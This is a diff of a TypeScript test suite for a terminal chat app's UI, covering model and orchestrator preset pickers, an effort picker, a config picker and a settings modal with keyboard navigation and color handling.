+    // 1. Enter or → opens the preset sub-view; ↑/↓ update the read-only Planner/Executor breakdown.
+    // Without onSelectCustomOrchestrator there is no Custom row: presets only.
+    const browse = picker(modelSession({ modelId: "gemini-4-neon", availableModels: orchestratorModels }), {
+      onSelectCustomOrchestrator: undefined,
+    });
+    const view = await mount(browse.element, browse.callbacks);
+    await view.run(
+      DOWN,
+      RIGHT,
+      {
+        sees: ["Orchestrator Presets", "❯ Neon", "Carbon", "Argon", "Planner:", "Gemini 4 Neon", "Executor:", "Gemini 4 Hydrogen", "○ preset", "(read-only)"],
+        lacks: ["Gemini 4 Carbon"],
+      },
+      DOWN,
+      { sees: ["❯ Carbon", "Gemini 4 Carbon", "Gemini 4 Hydrogen", "● high", "(read-only)"], lacks: ["Gemini 4 Neon"] },
+      DOWN,
+      { sees: ["❯ Argon", "Gemini 4 Argon", "○ preset"] },
+      // ← and Esc return to the model list with Orchestrator still focused; nothing is chosen.
+      LEFT,
+      { sees: ["Select Model", "▎ [OR] Orchestrator"], quiet: true },
+      ENTER,
+      { sees: ["Orchestrator Presets"] },
+      ESC,
+      { sees: ["Select Model", "▎ [OR] Orchestrator"], quiet: true },
+    );
+    await view.unmount();
+
+    // 2. With history a preset switch asks first; n/Esc return to the sub-view, y selects.
+    const confirm = picker(modelSession({ modelId: "gemini-4-neon", availableModels: orchestratorModels }), {
+      hasHistory: true,
+      onSelectCustomOrchestrator: undefined,
+    });
+    const confirmView = await mount(confirm.element, confirm.callbacks);
+    const backInPresets = { sees: ["Orchestrator Presets", "❯ Carbon"], quiet: true };
+    await confirmView.run(
+      DOWN, ENTER, DOWN, ENTER,
+      { sees: ["Switch to Orchestrator (Carbon)?", /uncached/i], quiet: true },
+      "n", backInPresets,
+      ENTER, { sees: [/uncached/i] },
+      ESC, backInPresets,
+      ENTER, "y",
+    );
+    expect(confirm.onSelect.mock.calls).toEqual([["gemini-pro-orchestrator", undefined]]);
+    await confirmView.unmount();
+
+    // 3. The active marker and initial focus follow role === "planner", not the config alone.
+    const orchestratorConfig = {
+      ...DEFAULT_ORCHESTRATOR_CONFIG,
+      enabled: true,
+      planner: { model: "gemini-4-neon", effort: "medium" as const },
+      builder: { model: "gemini-4-hydrogen", effort: "medium" as const },
+    };
+    const baseModels = [
+      { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+      { modelId: "gemini-4-hydrogen", name: "Gemini 4 Hydrogen" },
+      { modelId: "gemini-pro-orchestrator-neon", name: "Orchestrator (Neon)" },
+    ];
+    const lineOf = (frame: string, text: string) => frame.split("\n").find((l) => l.includes(text)) ?? "";
+    for (const role of ["planner", undefined] as const) {
+      const p = picker(
+        modelSession({ modelId: "gemini-4-neon", thoughtLevel: "medium", role, availableModels: baseModels }),
+        { orchestratorConfig, columns: 100 },
+      );
+      const roleView = await mount(p.element);
+      const orchLine = lineOf(roleView.frame(), "[OR] Orchestrator");
+      const neonLine = lineOf(roleView.frame(), "Gemini 4 Neon");
+      if (role === "planner") {
+        expect(orchLine).toContain("▎ [OR] Orchestrator");
+        expect(orchLine).toContain("● active");
+        expect(neonLine).not.toContain("● active");
+        await roleView.run(ENTER, { sees: ["Custom Orchestrator", "● active"] });
+      } else {
+        expect(neonLine).toContain("▎");
+        expect(neonLine).toContain("● active");
+        expect(orchLine).not.toContain("● active");
+        expect(orchLine).not.toContain("(custom)");
+        await roleView.run(DOWN, DOWN, ENTER, { sees: ["Custom Orchestrator"], lacks: ["● active"] });
+      }
+      await roleView.unmount();
+    }
+
+    // 4. Moving up inside a scrolled preset window keeps the window (no reset to the top).
+    const scroll = picker(
+      modelSession({
+        modelId: "gemini-4-neon",
+        availableModels: [
+          { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+          { modelId: "gemini-pro-orchestrator-neon", name: "Orchestrator (Neon)" },
+          { modelId: "gemini-pro-orchestrator-argon", name: "Orchestrator (Argon)" },
+          { modelId: "gemini-pro-orchestrator", name: "Orchestrator (Carbon)" },
+        ],
+      }),
+      { columns: 100, maxVisibleModels: 2 },
+    );
+    const scrollView = await mount(scroll.element);
+    // Custom, Neon, Argon, Carbon with a window of 2: after ↓↓↑ the window stays on Neon + Argon.
+    await scrollView.run(DOWN, ENTER, DOWN, DOWN, UP, { sees: ["❯ Neon", "Argon"], lacks: ["Custom Orchestrator"] });
+  });
+
+  it("Custom Orchestrator: Tab/←→/[ ] edit Planner and Executor, Enter applies, s saves as default, mid-session confirms, summary matches the view", async () => {
+    const custom = {
+      plannerModelId: "gemini-4-carbon",
+      plannerEffort: "high",
+      builderModelId: "gemini-4-hydrogen",
+      builderEffort: "xhigh",
+    };
+    const p = picker(
+      modelSession({
+        modelId: "gemini-4-neon",
+        thoughtLevel: "medium",
+        availableModels: [
+          { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+          { modelId: "gemini-4-carbon", name: "Gemini 4 Carbon" },
+          { modelId: "gemini-4-hydrogen", name: "Gemini 4 Hydrogen" },
+          { modelId: "gemini-pro-orchestrator-neon", name: "Orchestrator (Neon)" },
+        ],
+        availableThoughtLevels: [
+          { value: "low", name: "Low" },
+          { value: "medium", name: "Medium" },
+          { value: "high", name: "High" },
+        ],
+        modelThoughtLevels: {
+          "gemini-4-neon": ["low", "medium", "high"],
+          "gemini-4-carbon": ["medium", "high", "xhigh"],
+          "gemini-4-hydrogen": ["low", "medium", "xhigh"],
+        },
+      }),
+      { columns: 100 },
+    );
+    const view = await mount(p.element);
+    await view.run(
+      // Neon, Carbon, Hydrogen, then Orchestrator: Enter opens presets, Enter again opens Custom.
+      DOWN, DOWN, DOWN, ENTER,
+      { sees: ["Custom Orchestrator"] },
+      ENTER,
+      { sees: ["Custom Orchestrator", "Planner", "Executor", "1 of 3", "Effort", "Tab model/effort", "s save default", "[Gemini 4 Neon]"] },
+      RIGHT,
+      { sees: ["[Gemini 4 Carbon]", "2 of 3"] },
+      TAB, RIGHT,
+      { sees: ["[high]"] },
+      // Executor row starts on Hydrogen (medium); → cycles its effort, [ and ] step it.
+      DOWN, RIGHT,
+      { sees: [/xhigh/i] },
+      "[",
+      { sees: [/\[medium\]/i] },
+      "]",
+      { sees: [/\[xhigh\]/i] },
+      ENTER,
+    );
+    expect(p.onSelectCustomOrchestrator).toHaveBeenLastCalledWith(custom, { saveAsDefault: false });
+    await view.run("s");
+    expect(p.onSelectCustomOrchestrator).toHaveBeenLastCalledWith(custom, { saveAsDefault: true });
+    expect(p.onSelectCustomOrchestrator).toHaveBeenCalledTimes(2);
+    await view.unmount();
+
+    // Without built-in presets the Orchestrator row goes straight to Custom; with history a
+    // Planner model change asks first (n goes back), then applies.
+    const mid = picker(
+      modelSession({
+        modelId: "gemini-4-neon",
+        availableModels: [
+          { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+          { modelId: "gemini-4-carbon", name: "Gemini 4 Carbon" },
+          { modelId: "gemini-4-hydrogen", name: "Gemini 4 Hydrogen" },
+        ],
+        modelThoughtLevels: {
+          "gemini-4-neon": ["low", "medium", "high"],
+          "gemini-4-carbon": ["medium", "high"],
+          "gemini-4-hydrogen": ["low", "medium"],
+        },
+      }),
+      { hasHistory: true, columns: 100 },
+    );
+    const midView = await mount(mid.element, mid.callbacks);
+    await midView.run(
+      DOWN, DOWN, DOWN, ENTER,
+      { sees: ["Planner", "Executor"], lacks: ["Orchestrator Presets"] },
+      RIGHT, ENTER,
+      { sees: [/uncached/i], quiet: true },
+      "n",
+      { sees: ["Planner", "Executor"], quiet: true },
+      ENTER, "y",
+    );
+    expect(mid.onSelectCustomOrchestrator.mock.calls).toEqual([
+      [
+        { plannerModelId: "gemini-4-carbon", plannerEffort: "medium", builderModelId: "gemini-4-hydrogen", builderEffort: "medium" },
+        { saveAsDefault: false },
+      ],
+    ]);
+    await midView.unmount();
+
+    // A built-in preset is current and no config is saved: the Custom row's summary uses the
+    // same Planner/Executor defaults as CustomOrchestratorView, never the preset itself.
+    const preset = picker(
+      modelSession({
+        modelId: "gemini-pro-orchestrator-neon",
+        availableModels: [
+          { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+          { modelId: "gemini-4-hydrogen", name: "Gemini 4 Hydrogen" },
+          { modelId: "gemini-pro-orchestrator-neon", name: "Orchestrator (Neon)" },
+        ],
+      }),
+      { columns: 110 },
+    );
+    const presetView = await mount(preset.element);
+    await presetView.run(ENTER, { sees: ["Custom Orchestrator", "Neon → Hydrogen(med)", "● active"], lacks: ["Orch·Ne →"] });
+  });
+
+  // Every view fits its height budget.
+  it.each([
+    [
+      "CustomOrchestratorView at 60 columns, with the xhigh executor warning",
+      () =>
+        React.createElement(CustomOrchestratorView, {
+          session: modelSession({
+            availableModels: hydrogenModels,
+            modelThoughtLevels: {
+              "gemini-4-neon": ["low", "medium", "high"],
+              "gemini-4-hydrogen": ["low", "medium", "high", "xhigh"],
+            },
+          }),
+          models: hydrogenModels,
+          orchestratorConfig: {
+            ...DEFAULT_ORCHESTRATOR_CONFIG,
+            planner: { model: "gemini-4-neon", effort: "high" },
+            builder: { model: "gemini-4-hydrogen", effort: "xhigh" },
+          },
+          columns: 60,
+          maxHeightRows: 7,
+          onApply: vi.fn(),
+          onBack: vi.fn(),
+        }),
+      [],
+      7,
+      ["xhigh on executors"],
+    ],
+    [
+      "Orchestrator presets with a 3-row budget",
+      () =>
+        React.createElement(ModelPicker, {
+          session: modelSession({ modelId: "gemini-4-neon", availableModels: orchestratorModels }),
+          hasHistory: false,
+          columns: 100,
+          maxHeightRows: 3,
+          onSelect: vi.fn(),
+          onSelectCustomOrchestrator: vi.fn(),
+          onClose: vi.fn(),
+        }),
+      [DOWN, ENTER],
+      3,
+      [],
+    ],
+    [
+      "the model list with a 4-row budget",
+      () =>
+        React.createElement(ModelPicker, {
+          session: modelSession(),
+          hasHistory: false,
+          columns: 100,
+          maxHeightRows: 4,
+          onSelect: vi.fn(),
+          onClose: vi.fn(),
+        }),
+      [],
+      4,
+      [],
+    ],
+    [
+      "EffortPicker with a 4-row budget",
+      () => React.createElement(EffortPicker, { session: effortSession(), maxHeightRows: 4, onSelect: vi.fn(), onClose: vi.fn() }),
+      [],
+      4,
+      [],
+    ],
+  ] as const)("%s", async (_name, element, keys, maxRows, sees) => {
+    const view = await mount(element());
+    await view.run(...keys, { sees: [...sees] });
+    expect(view.frame().split("\n").length).toBeLessThanOrEqual(maxRows);
+  });
+
+  it("applies the effort step to the model moved to in the same chunk", async () => {
+    const onSelect = vi.fn();
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(ModelPicker, {
+          session: modelSession({ modelId: "gemini-4-neon", thoughtLevel: "high" }),
+          hasHistory: false,
+          onSelect,
+          onClose: vi.fn(),
+        }),
+      );
+    });
+    await act(async () => {
+      instance.stdin.write("\u001b[B\u001b[C\r");
+    });
+    expect(onSelect).toHaveBeenCalledExactlyOnceWith("claude-opus-5-5", "high");
+  });
+
+  it.each([
+    ["\u001b[B\u001b[C\r", { builderModelId: "gemini-4-neon", builderEffort: "medium" }],
+    ["\t\u001b[C\r", { plannerModelId: "gemini-4-neon", plannerEffort: "xhigh" }],
+  ])("CustomOrchestratorView applies what %j reached in one chunk", async (keys, expected) => {
+    const session = modelSession({
+      modelId: "gemini-4-neon",
+      availableModels: [
+        { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+        { modelId: "gemini-4-hydrogen", name: "Gemini 4 Hydrogen" },
+      ],
+      modelThoughtLevels: {
+        "gemini-4-neon": ["low", "medium", "high"],
+        "gemini-4-hydrogen": ["low", "medium", "high", "xhigh"],
+      },
+    });
+    const onApply = vi.fn();
+    let inst!: ReturnType<typeof render>;
+    await act(async () => {
+      inst = render(
+        React.createElement(CustomOrchestratorView, {
+          session,
+          models: session.availableModels,
+          orchestratorConfig: {
+            ...DEFAULT_ORCHESTRATOR_CONFIG,
+            planner: { model: "gemini-4-neon", effort: "high" },
+            builder: { model: "gemini-4-hydrogen", effort: "medium" },
+          },
+          onApply,
+          onBack: vi.fn(),
+        }),
+      );
+    });
+    await act(async () => {
+      inst.stdin.write(keys);
+    });
+    expect(onApply).toHaveBeenCalledTimes(1);
+    expect(onApply.mock.calls[0]![0]).toMatchObject(expected);
+    await act(async () => {
+      inst.unmount();
+    });
+  });
+});
+
+describe("EffortPicker", () => {
+  const orchestrator = { modelId: "gemini-pro-orchestrator-neon", thoughtLevel: "", availableThoughtLevels: [] };
+
+  // keys -> onSelect calls and onClose calls. Orchestrator has a fixed effort: only a notice, closed by Enter/Esc.
+  it.each([
+    ["Enter applies for this session", {}, [RIGHT, ENTER], [["high", { saveAsDefault: false }]], 0],
+    ["← then Enter", {}, [LEFT, ENTER], [["low", { saveAsDefault: false }]], 0],
+    ["s saves as default", {}, [RIGHT, "s"], [["high", { saveAsDefault: true }]], 0],
+    ["S saves as default", {}, [RIGHT, "S"], [["high", { saveAsDefault: true }]], 0],
+    ["Esc closes", {}, [ESC], [], 1],
+    ["fixed effort: keys are ignored, Enter closes", orchestrator, [{ sees: [/can't be changed for Orchestrator \(Neon\)/] }, RIGHT, "s", ENTER], [], 1],
+    ["fixed effort: Esc closes", orchestrator, [ESC], [], 1],
+  ] as const)("%s", async (_name, overrides, steps, selects, closes) => {
+    const onSelect = vi.fn();
+    const onClose = vi.fn();
+    const view = await mount(
+      React.createElement(EffortPicker, {
+        session: effortSession({ thoughtLevel: "medium", ...overrides } as Partial<SessionState>),
+        onSelect,
+        onClose,
+      }),
+    );
+    await view.run(...(steps as readonly Step[]));
+    expect(onSelect.mock.calls).toEqual(selects);
+    expect(onClose).toHaveBeenCalledTimes(closes);
+  });
+
+  function turns(effort: string, count: number, totalTokens: number): TurnStatRecord[] {
+    return Array.from({ length: count }, (_, i) => ({
+      ts: 1000 + i,
+      sessionId: "s-1",
+      modelId: "gemini-4-neon",
+      effort,
+      inputTokens: totalTokens * 0.4,
+      outputTokens: totalTokens * 0.4,
+      cachedReadTokens: 0,
+      cachedWriteTokens: 0,
+      thoughtTokens: totalTokens * 0.2,
+      totalTokens,
+    }));
+  }
+
+  // Measured "≈N× vs medium" needs >= 5 turns on both the shown level and the default (medium).
+  it.each([
+    ["5 turns on high and medium", 5, 5, [], true],
+    ["on the default level itself", 5, 5, [LEFT], false],
+    ["xhigh has only 3 turns", 5, 5, [RIGHT], false],
+    ["medium has only 4 turns", 4, 5, [], false],
+  ] as const)("effort multiplier: %s -> shown %s", async (_name, mediumTurns, highTurns, keys, shown) => {
+    const view = await mount(
+      React.createElement(EffortPicker, {
+        session: effortSession({ modelId: "gemini-4-neon", thoughtLevel: "high" }),
+        statsTurns: [...turns("medium", mediumTurns, 500), ...turns("high", highTurns, 1000), ...turns("xhigh", 3, 1500)],
+        onSelect: vi.fn(),
+        onClose: vi.fn(),
+      }),
+    );
+    await view.run(...keys);
+    if (shown) expect(view.frame()).toContain(`≈2× vs medium · your last ${highTurns} turns`);
+    else expect(view.frame()).not.toContain("vs medium");
+  });
+});
+
+describe("ConfigPicker", () => {
+  it("mode: Down + Enter calls onSelectConfig('mode', value)", async () => {
+    const onSelectConfig = vi.fn();
+    const view = await mount(
+      React.createElement(ConfigPicker, {
+        kind: "mode",
+        session: pickerSession({ modeId: "default" }),
+        onSelectConfig,
+        onClose: vi.fn(),
+      }),
+    );
+    await view.run({ sees: ["Select Mode"] }, DOWN, ENTER);
+    expect(onSelectConfig).toHaveBeenCalledWith("mode", "accept-edits");
+  });
+
+  // A legacy alias marks its canonical accent as current; Enter selects from there.
+  it.each([
+    ["cyan", "teal", [DOWN, DOWN, ENTER], "indigo"],
+    ["green", "mint", [ENTER], "mint"],
+    ["yellow", "amber", [ENTER], "amber"],
+    ["magenta", "lavender", [ENTER], "lavender"],
+    ["blue", "sky", [ENTER], "sky"],
+    ["red", "coral", [ENTER], "coral"],
+    ["white", "sand", [ENTER], "sand"],
+  ] as const)("color: current %s is shown as %s, keys select %s", async (alias, canonical, keys, selected) => {
+    const onSelectColor = vi.fn();
+    const onSelectConfig = vi.fn();
+    const view = await mount(
+      React.createElement(ConfigPicker, {
+        kind: "color",
+        session: pickerSession(),
+        currentColor: alias,
+        onSelectConfig,
+        onSelectColor,
+        onClose: vi.fn(),
+      }),
+    );
+    expect(view.frame()).toContain("Select session color");
+    const currentLine = view.frame().split("\n").find((line) => line.includes("(current)")) ?? "";
+    expect(currentLine).toContain(canonical);
+    await view.run(...keys);
+    expect(onSelectColor).toHaveBeenCalledWith(selected);
+    expect(onSelectConfig).not.toHaveBeenCalled();
+  });
+});
 
 describe("<SettingsModal />", () => {
-  afterEach(async () => {
-    await act(async () => {
-      cleanup();
-    });
-  });
+  const baseConfig: LocalConfig = {
+    fileIcons: "unicode",
+    chatDetail: "detailed",
+    defaultMode: "auto",
+    quotaEnabled: true,
+    stickyHeader: true,
+    headerSize: "full",
+  };
 
-  it("renders tab bar and switches across all 4 tabs with ←/→ and closes on Esc", async () => {
-    const props = makeProps({ initialTab: "status" });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    const initialFrame = instance.lastFrame() ?? "";
-    expect(initialFrame).toContain("Status");
-    expect(initialFrame).toContain("Config");
-    expect(initialFrame).toContain("Usage");
-    expect(initialFrame).toContain("Stats");
-    expect(initialFrame).toContain("sess-1234");
-
-    // Status -> Config
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Quota polling");
-
-    // Config -> Usage
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Gemini Models");
-
-    // Usage -> Stats
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Favorite");
-
-    // Stats -> Usage -> Config -> Status with Left arrow
-    await act(async () => {
-      instance.stdin.write("\u001b[D");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Gemini Models");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[D");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Quota polling");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[D");
-    });
-    expect(instance.lastFrame() ?? "").toContain("sess-1234");
-
-    // Esc closes modal
-    await act(async () => {
-      instance.stdin.write("\u001b");
-      await flushEsc();
-    });
-    expect(props.onClose).toHaveBeenCalledTimes(1);
-  });
-
-  it("loads stats only after switching to the Stats tab", async () => {
+  it("navigates tabs with ←/→, loads stats lazily, shows 'no session' rows, and Esc unwinds search and editing before closing", async () => {
+    // Stats come from the store only once the Stats tab is first shown.
     const turns = makeStatsTurns();
     const getTurns = vi.fn(() => turns);
-    const statsStore: LocalStatsStore = {
-      getTurns,
-      recordTurn: vi.fn(),
-      subscribe: vi.fn(() => () => {}),
-    };
-    const props = makeProps({
-      initialTab: "config",
-      statsTurns: undefined,
-      statsStore,
-    });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
+    const statsStore: LocalStatsStore = { getTurns, recordTurn: vi.fn(), subscribe: vi.fn(() => () => {}) };
+    const props = makeProps({ initialTab: "status", statsTurns: undefined, statsStore });
+    const view = await mount(React.createElement(SettingsModal, props));
+    await view.run(
+      { sees: ["Status", "Config", "Usage", "Stats", "sess-1234"] },
+      RIGHT, { sees: ["Quota polling"] },
+      RIGHT, { sees: ["Gemini Models"] },
+    );
     expect(getTurns).not.toHaveBeenCalled();
-
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-      instance.stdin.write("\u001b[C");
-    });
-
-    expect(instance.lastFrame() ?? "").toContain("Favorite:");
+    await view.run(
+      RIGHT, { sees: ["Favorite"] },
+      LEFT, { sees: ["Gemini Models"] },
+      LEFT, { sees: ["Quota polling"] },
+      LEFT, { sees: ["sess-1234"] },
+    );
     expect(getTurns).toHaveBeenCalled();
-    await act(async () => {
-      cleanup();
-    });
+    await view.run(ESC);
+    expect(props.onClose).toHaveBeenCalledTimes(1);
+    await view.unmount();
+
+    // No session: global status rows, "no session" for session rows; every tab still renders.
+    const noSession = await mount(
+      React.createElement(
+        SettingsModal,
+        makeProps({ initialTab: "status", session: null, accountTier: { id: "pro", name: "Google AI Pro" } }),
+      ),
+    );
+    await noSession.run(
+      { sees: ["v0.1.0", "1.5.25", "Google AI Pro", "/workspace/supergravity", "no session"] },
+      RIGHT, { sees: ["Quota"] },
+      RIGHT, { sees: ["Session tokens"] },
+      RIGHT, { sees: ["All time"] },
+    );
+    await noSession.unmount();
+
+    // Each Esc in one tick unwinds one level: editor, then search query/focus, then the modal.
+    const onClose = vi.fn();
+    const esc = await mount(React.createElement(SettingsModal, makeProps({ initialTab: "config", onClose })), [onClose]);
+    await esc.run("/", KITTY_ESC, { quiet: true }, "/", KITTY_ESC + KITTY_ESC);
+    expect(onClose).toHaveBeenCalledTimes(1);
+    onClose.mockClear();
+    await esc.run("quota", { sees: ["quota"] }, KITTY_ESC + KITTY_ESC);
+    expect(onClose).toHaveBeenCalledTimes(1);
+    await esc.unmount();
+
+    const onCloseEditing = vi.fn();
+    const editing = await mount(React.createElement(SettingsModal, makeProps({ initialTab: "config", onClose: onCloseEditing })));
+    // Auto-compact threshold is the 9th row.
+    await editing.run(...Array<string>(8).fill(DOWN), ENTER, { sees: ["Applies on next launch"] }, KITTY_ESC + KITTY_ESC);
+    expect(onCloseEditing).toHaveBeenCalledTimes(1);
+    onCloseEditing.mockClear();
+    // "compact" also matches Header size: move to the Auto-compact row before editing.
+    await editing.run("compact", DOWN, ENTER, { sees: ["Applies on next launch"] }, KITTY_ESC + KITTY_ESC + KITTY_ESC);
+    expect(onCloseEditing).toHaveBeenCalledTimes(1);
   });
 
-  it("does not emit hardcoded red ContextPanel colors under NO_COLOR", async () => {
-    const previousNoColor = process.env.NO_COLOR;
-    process.env.NO_COLOR = "1";
-    try {
-      expect(contextPanelUsageColor(96, "none")).toBeUndefined();
-      expect(contextPanelUsageColor(79, "truecolor")).toBeUndefined();
-      expect(contextPanelUsageColor(80, "truecolor")).toBe("#fde047");
-      expect(contextPanelUsageColor(95, "truecolor")).toBe("#f87171");
-      const stdout = Object.assign(new PassThrough(), {
-        isTTY: true,
-        columns: 80,
-        rows: 24,
-      });
+  it("under NO_COLOR (color mode none) the context panel emits no color SGR at all", async () => {
+    const prevLevel = chalk.level;
+    chalk.level = 3;
+    const renderPanel = async (colorMode: ColorMode) => {
+      const stdout = Object.assign(new PassThrough(), { isTTY: true, columns: 80, rows: 24 });
       const stdin = Object.assign(new PassThrough(), {
         isTTY: true,
         setRawMode: () => stdin,
         ref: () => stdin,
         unref: () => stdin,
       });
-      let rawOutput = "";
+      let raw = "";
       stdout.on("data", (chunk: Buffer) => {
-        rawOutput += chunk.toString();
+        raw += chunk.toString();
       });
       let instance!: ReturnType<typeof inkRender>;
       await act(async () => {
         instance = inkRender(
-          React.createElement(ContextPanel, {
-            session: settingsSession({
-              contextUsage: { used: 384_000, size: 400_000 },
-            }),
-            launchAutoCompact: null,
-            columns: 80,
-            onClose: vi.fn(),
-          }),
+          <ThemeProvider modelId="gemini-2.5-pro" colorMode={colorMode}>
+            <ContextPanel
+              session={settingsSession({ contextUsage: { used: 384_000, size: 400_000 } })}
+              launchAutoCompact={null}
+              columns={80}
+              onClose={vi.fn()}
+            />
+          </ThemeProvider>,
           {
             stdout: stdout as unknown as NodeJS.WriteStream,
             stdin: stdin as unknown as NodeJS.ReadStream,
@@ -2490,740 +1614,237 @@ describe("<SettingsModal />", () => {
             patchConsole: false,
           },
         );
-        await new Promise((resolve) => setTimeout(resolve, 100));
       });
-
-      expect(rawOutput).not.toMatch(/\u001b\[(?:31|91|38;2;239;68;68)m/);
+      await vi.waitFor(() => expect(stripVTControlCharacters(raw)).toContain("96%"));
       await act(async () => {
         instance.unmount();
       });
+      return raw;
+    };
+    // Foreground/background color parameters: 30-37, 38;…, 39-47, 48;…, 90-97, 100-107.
+    const COLOR_SGR = /\u001b\[(?:[0-9]+;)*(?:3[0-9]|4[0-9]|9[0-7]|10[0-7])(?:;[0-9]+)*m/;
+    try {
+      expect(await renderPanel("truecolor")).toMatch(COLOR_SGR);
+      expect(await renderPanel("none")).not.toMatch(COLOR_SGR);
     } finally {
-      if (previousNoColor === undefined) {
-        delete process.env.NO_COLOR;
-      } else {
-        process.env.NO_COLOR = previousNoColor;
-      }
+      chalk.level = prevLevel;
     }
   });
 
-  it("lists all 4 settings on Config tab, supports search filtering, and Esc clears search before closing", async () => {
+  // Config tab: keys (often a search, then Enter/Space) -> onUpdateConfig patches and onClose calls.
+  it.each<[string, Partial<LocalConfig>, Step[], object[], number?]>([
+    [
+      "Default model cycles from the session catalog; the mode row shows its description",
+      { defaultMode: "accept-edits" },
+      [{ sees: ["Default model", "agy default", "Auto-accept file edits"] }, ENTER],
+      [{ defaultModel: "gemini-2.5-pro" }],
+    ],
+    ["Default mode cycles", { defaultMode: "accept-edits" }, [DOWN, ENTER], [{ defaultMode: "default" }]],
+    ["Quota polling toggles", {}, [DOWN, DOWN, ENTER], [{ quotaEnabled: false }]],
+    ["Quota polling back on", { quotaEnabled: false }, ["quota polling", { sees: [/Quota polling.*off/] }, ENTER], [{ quotaEnabled: true }]],
+    ["Default effort cycles", { defaultEffort: "low" }, ["default effort", ENTER], [{ defaultEffort: "medium" }]],
+    ["Session header toggles with Space", {}, [{ sees: ["pinned"] }, DOWN, DOWN, DOWN, DOWN, " "], [{ stickyHeader: false }]],
+    ["Session header back to pinned", { stickyHeader: false }, [{ sees: ["scroll with chat"] }, DOWN, DOWN, DOWN, DOWN, " "], [{ stickyHeader: true }]],
+    ["Header size full -> small", {}, [{ sees: ["Header size"] }, "header size", ENTER], [{ headerSize: "small" }]],
+    ["Header size small -> full", { headerSize: "small" }, [{ sees: ["small"] }, "header size", ENTER], [{ headerSize: "full" }]],
+    ["File icons cycle", {}, ["file icons", ENTER], [{ fileIcons: "nerd" }]],
+    ["Chat view cycles", {}, ["chat view", ENTER], [{ chatDetail: "balanced" }]],
+    ["Notifications toggle", {}, ["notifications", ENTER], [{ notifications: false }]],
+    [
+      "Orchestrator toggles; xhigh builder effort warns",
+      { orchestrator: orchestratorConfig({ builder: { effort: "xhigh" } }) },
+      [{ sees: ["Orchestrator", "Max parallel builders", "Builder effort", "tier-spread savings", "Planner keepalive"] }, "orchestrator", ENTER],
+      [{ orchestrator: { enabled: true } }],
+    ],
+    ["Max parallel builders steps up", { orchestrator: orchestratorConfig() }, ["max parallel", ENTER], [{ orchestrator: { maxParallel: 4 } }]],
+    ["Builder effort cycles", { orchestrator: orchestratorConfig({ builder: { effort: "xhigh" } }) }, ["builder effort", ENTER], [{ orchestrator: { builder: { effort: "max" } } }]],
+    [
+      "Planner keepalive toggles",
+      { orchestrator: orchestratorConfig() },
+      ["keepalive", ENTER],
+      [{ orchestrator: { plannerCacheKeepalive: { enabled: true, onlyWhileBuildersActive: true } } }],
+    ],
+    [
+      "search narrows the list; Esc clears it before closing",
+      { autoCompactOverride: "600K" },
+      [
+        { sees: ["Quota polling", "Default effort", "Session header", "Auto-compact threshold"] },
+        "header",
+        { sees: ["Session header"], lacks: ["Quota polling", "Default effort", "Auto-compact threshold"] },
+        ESC,
+        { sees: ["Quota polling", "Session header"], quiet: true },
+        "/compact",
+        { sees: ["Auto-compact threshold"], lacks: ["Quota polling"] },
+        ESC,
+        { quiet: true },
+        ESC,
+      ],
+      [],
+      1,
+    ],
+    // Auto-compact threshold: inline editor, validated on Enter; empty or "default" clears it.
+    ["auto-compact rejects 'off'", {}, ["threshold", ENTER, { sees: ["Applies on next launch"] }, "off", ENTER, { sees: [/invalid/i] }], []],
+    ["auto-compact rejects '150%'", {}, ["threshold", ENTER, "150%", ENTER, { sees: [/invalid/i] }], []],
+    ["auto-compact accepts '600K' after Backspace edits", {}, ["threshold", ENTER, "off", ENTER, "\x7f\x7f\x7f", "600K", ENTER], [{ autoCompactOverride: "600K" }]],
+    ["auto-compact: empty clears", {}, ["threshold", ENTER, ENTER], [{ autoCompactOverride: undefined }]],
+    ["auto-compact: 'default' clears", { autoCompactOverride: "600K" }, ["threshold", ENTER, "\x7f\x7f\x7f\x7f", "default", ENTER], [{ autoCompactOverride: undefined }]],
+    [
+      "auto-compact: ←/→ don't switch tabs while editing; Esc leaves the editor, not the modal",
+      {},
+      ["threshold", ENTER, "500K", RIGHT, { sees: ["Auto-compact threshold:"] }, ESC, { sees: ["Auto-compact threshold"] }],
+      [],
+    ],
+  ])("%s", async (_name, config, steps, patches, closes) => {
+    const onUpdateConfig = vi.fn();
+    const onClose = vi.fn();
     const props = makeProps({
       initialTab: "config",
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-        autoCompactOverride: "600K",
-      },
-    });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    const allFrame = instance.lastFrame() ?? "";
-    expect(allFrame).toContain("Quota polling");
-    expect(allFrame).toContain("Default effort");
-    expect(allFrame).toContain("Session header");
-    expect(allFrame).toContain("Auto-compact threshold");
-    expect(allFrame).toContain("Applies on next launch");
-
-    // Once the launch-time value equals the saved one, the note disappears.
-    await act(async () => {
-      instance.rerender(
-        React.createElement(SettingsModal, {
-          ...props,
-          launchAutoCompact: parseAutoCompactOverride("600K"),
-        }),
-      );
-    });
-    expect(instance.lastFrame() ?? "").not.toContain("Applies on next launch");
-
-    // Typing narrows list
-    await act(async () => {
-      instance.stdin.write("header");
-    });
-    const filteredFrame = instance.lastFrame() ?? "";
-    expect(filteredFrame).toContain("Session header");
